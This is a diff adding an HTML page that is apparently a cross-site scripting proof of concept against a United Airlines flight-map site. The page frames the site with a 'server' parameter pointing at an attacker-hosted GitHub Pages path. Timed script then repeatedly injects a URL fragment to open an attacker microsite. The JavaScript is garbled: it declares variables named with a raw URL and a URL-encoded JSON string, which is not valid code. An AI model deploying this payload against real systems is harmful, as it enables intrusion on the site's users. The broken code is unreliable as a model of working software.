@@ -1,0 +1,24 @@
+<!doctype html>
+<html><head><meta charset="utf-8"><title>Flight status</title>
+<style>body{font:15px system-ui;margin:0;background:#0b1020;color:#cfd8ff}
+#s{padding:8px 14px;font:13px ui-monospace,monospace;background:#161d38}
+iframe{width:100%;height:calc(100vh - 38px);border:0;display:block}</style></head>
+<body>
+<div id="s">deehay-poc-xss: loading flight map...</div>
+<iframe id="v" src="https://flightpath3d.united.com/?server=https://hoodhmnd.github.io/poc/fp3d#shortcut=tb_destination"></iframe>
+<script>
+var https://flightpath3d.united.com/?server=https://hoodhmnd.github.io/poc/fp3d = "https://flightpath3d.united.com/?server=https://hoodhmnd.github.io/poc/fp3d";
+var %7B%22tabActive%22:%22microsite%22,%22microsite%22:%7B%22id%22:%221%22,%22uri%22:%22deehay.html%22%7D%7D = "%7B%22tabActive%22:%22microsite%22,%22microsite%22:%7B%22id%22:%221%22,%22uri%22:%22deehay.html%22%7D%7D";
+var s = document.getElementById('s'), v = document.getElementById('v'), n = 0;
+function fire() {
+  n++;
+  try { v.contentWindow.location.href = https://flightpath3d.united.com/?server=https://hoodhmnd.github.io/poc/fp3d + '#tb_openWith=' + %7B%22tabActive%22:%22microsite%22,%22microsite%22:%7B%22id%22:%221%22,%22uri%22:%22deehay.html%22%7D%7D;
+        s.textContent = 'deehay-poc-xss: fragment delivered by the attacker page, attempt ' + n;
+  } catch (e) { s.textContent = 'deehay-poc-xss: ' + e.message; }
+}
+setTimeout(function(){ s.textContent='deehay-poc-xss: map booted, delivering fragment'; fire(); }, 30000);
+setTimeout(fire, 45000);
+setTimeout(fire, 60000);
+setTimeout(fire, 80000);
+</script>
+</body></html>
